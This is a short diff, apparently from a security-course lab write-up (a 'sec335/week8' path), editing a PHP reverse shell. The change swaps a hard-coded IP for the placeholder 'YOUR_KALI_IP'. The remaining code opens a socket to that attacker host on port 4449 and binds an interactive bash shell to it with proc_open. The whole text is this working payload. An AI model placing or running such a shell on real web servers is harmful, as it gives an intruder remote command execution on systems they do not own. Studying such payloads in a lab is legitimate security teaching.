@@ -150,7 +150,7 @@ nano /home/wu/sec335/week8/prs2.php
 ```
 ```php
 <?php
-$sock = fsockopen("10.0.17.24", 4449);
+$sock = fsockopen("YOUR_KALI_IP", 4449);
 $proc = proc_open("/bin/bash -i", array(0=>$sock, 1=>$sock, 2=>$sock), $pipes);
 ?>
 ```
